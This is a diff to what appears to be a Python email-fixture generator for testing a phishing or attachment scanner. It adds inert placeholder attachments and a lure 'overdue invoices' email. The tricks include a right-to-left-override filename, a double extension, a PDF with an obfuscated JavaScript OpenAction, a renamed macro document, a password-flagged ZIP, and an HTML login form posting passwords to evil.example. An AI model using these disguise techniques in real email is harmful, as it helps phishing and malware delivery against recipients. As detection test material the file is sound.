@@ -381,6 +381,95 @@ Content-Transfer-Encoding: 7bit
 {LINK_TRICKS_HTML}
 """
 
+# --- 11. attachment tricks --------------------------------------------------
+# Payloads are inert placeholders that only carry the right magic bytes.
+
+FAKE_PE = b"MZ\x90\x00 synthetic placeholder, not a real program"
+FAKE_LNK = bytes.fromhex("4c0000000114020000000000c000000000000046") + b" placeholder"
+JS_PDF = (
+    b"%PDF-1.7\n1 0 obj << /Type /Catalog /OpenAction 2 0 R >> endobj\n"
+    b"2 0 obj << /S /J#61vaScript /JS (app.alert('synthetic')) >> endobj\n%%EOF\n"
+)
+LOGIN_HTML = b"<!DOCTYPE html><html><body><form action='https://evil.example/p'>" \
+             b"<input name='password'></form></body></html>"
+RTLO_NAME = "invoice\u202efdp.exe"  # displays as "invoiceexe.pdf"
+
+
+def make_zip(entries: dict[str, bytes], encrypted: bool = False) -> bytes:
+    """Deterministic ZIP (fixed dates, stored). With encrypted=True the
+    "encrypted" flag is set in every header, which is all a listing sees;
+    zipfile itself cannot write encrypted archives."""
+    import io
+    import zipfile
+
+    buffer = io.BytesIO()
+    with zipfile.ZipFile(buffer, "w", zipfile.ZIP_STORED) as archive:
+        for name, data in entries.items():
+            archive.writestr(zipfile.ZipInfo(name, date_time=(2026, 1, 1, 0, 0, 0)), data)
+    data = bytearray(buffer.getvalue())
+    if encrypted:
+        for signature, flag_offset in ((b"PK\x03\x04", 6), (b"PK\x01\x02", 8)):
+            start = 0
+            while (index := data.find(signature, start)) != -1:
+                data[index + flag_offset] |= 0x01
+                start = index + 4
+    return bytes(data)
+
+
+DOCS_ZIP = make_zip({"Invoice.pdf.lnk": FAKE_LNK, "readme.txt": b"see the invoice"})
+SECURE_ZIP = make_zip({"statement.pdf": b"%PDF-1.4 placeholder"}, encrypted=True)
+RENAMED_DOCM = make_zip({
+    "[Content_Types].xml": b"<Types/>",
+    "word/document.xml": b"<w:document/>",
+    "word/vbaProject.bin": b"\xd0\xcf\x11\xe0 placeholder",
+})
+
+
+def attachment_part(filename: str, content_type: str, data: bytes) -> str:
+    if filename.isascii():
+        disposition = f'attachment; filename="{filename}"'
+    else:
+        disposition = f"attachment;\n filename*=UTF-8''{quote(filename)}"
+    return (
+        f"Content-Type: {content_type}\n"
+        f"Content-Disposition: {disposition}\n"
+        "Content-Transfer-Encoding: base64\n\n"
+        f"{b64(data)}\n"
+    )
+
+
+ATTACHMENT_FILES = [
+    ("Invoice_2026.pdf.exe", "application/pdf", FAKE_PE),
+    (RTLO_NAME, "application/octet-stream", FAKE_PE),
+    ("scan.pdf", "application/pdf", FAKE_PE),
+    ("documents.zip", "application/zip", DOCS_ZIP),
+    ("secure.zip", "application/zip", SECURE_ZIP),
+    ("Report.docx", "application/vnd.openxmlformats-officedocument.wordprocessingml.document", RENAMED_DOCM),
+    ("statement.pdf", "application/pdf", JS_PDF),
+    ("login.html", "text/html", LOGIN_HTML),
+]
+
+MALWARE_ATTACHMENTS = (
+    """
+From: Accounts <billing@fabrikam-invoices.example>
+To: yossi@fabrikam.example
+Subject: Overdue invoices
+Date: Sat, 26 Dec 2026 08:00:00 +0200
+Message-ID: <att-011@fabrikam-invoices.example>
+MIME-Version: 1.0
+Content-Type: multipart/mixed; boundary="MIX-0011"
+
+--MIX-0011
+Content-Type: text/plain; charset=utf-8
+Content-Transfer-Encoding: 7bit
+
+All documents attached. The password for secure.zip is 4471.
+
+"""
+    + "".join(f"--MIX-0011\n{attachment_part(*spec)}\n" for spec in ATTACHMENT_FILES)
+    + "--MIX-0011--\n"
+)
+
 FIXTURES = {
     "plain.eml": PLAIN,
     "html_links.eml": HTML_LINKS,
@@ -392,6 +481,7 @@ FIXTURES = {
     "no_auth.eml": NO_AUTH,
     "display_name_spoof.eml": DISPLAY_NAME_SPOOF,
     "link_tricks.eml": LINK_TRICKS,
+    "malware_attachments.eml": MALWARE_ATTACHMENTS,
 }
 
 if __name__ == "__main__":
